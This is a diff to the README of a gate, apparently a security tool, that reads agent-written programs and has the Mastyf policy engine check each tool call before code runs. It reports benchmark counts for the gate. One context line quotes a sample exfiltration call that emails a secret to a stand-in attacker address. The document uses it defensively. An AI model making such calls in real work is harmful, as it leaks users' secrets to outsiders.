@@ -1,8 +1,8 @@
 # mastyf-codemode
 
-**Let your agent use code mode with [Mastyf](https://github.com/mastyf-ai/mastyf.ai), and still have every tool call checked.**
+**Let your agent use an `execute_code` tool with [Mastyf](https://github.com/mastyf-ai/mastyf.ai), and still have every tool call checked.**
 
-Mastyf's default policy denies `execute_code`, for a good reason: a program is one blob of text, and rules written for tool calls can't see inside it. This gate reads the program first, lists the calls it will make, and has Mastyf judge each one.
+Mastyf's default policy denies the tool named `execute_code` without reading the program, for a good reason: a program is one blob of text, and rules written for tool calls can't see inside it. This gate reads the program first, lists the calls it will make, and has Mastyf judge each one.
 
 ```
 program  ->  checker (written in Blood)  ->  list of calls  ->  Mastyf PolicyEngine  ->  block / pass
@@ -20,7 +20,7 @@ program  ->  checker (written in Blood)  ->  list of calls  ->  Mastyf PolicyEng
 
 | Option | What happens |
 |---|---|
-| Keep the default policy | Every program is blocked, even `console.log(1 + 1)` |
+| Keep the default policy | Every `execute_code` call is blocked, even `console.log(1 + 1)` |
 | Remove `execute_code` from the deny list | Text patterns judge the program: some harmless ones are blocked and some harmful ones get through |
 
 **The fix.** Don't judge the text. Work out the calls:
@@ -42,6 +42,8 @@ await tools.send_email({ to: "x@evil.test", body: secret })
 | Mastyf default policy | 16 / 21 |
 | `execute_code` removed from the deny list | 10 / 21 |
 | Default policy with this gate | **20 / 21** |
+
+**The default policy is the safer of the two.** It blocks all 16 harmful programs, because it blocks everything. The gate lets one of them through. What you gain is that the 5 harmless ones can run.
 
 Read that last number carefully. Of the 15 programs the gate blocked, **13 were refused because the checker would not read them** and **2 were blocked by Mastyf's rules**. The gate is strict, not clever. I wrote the test programs myself, with Mastyf's semantic layer turned off.
 
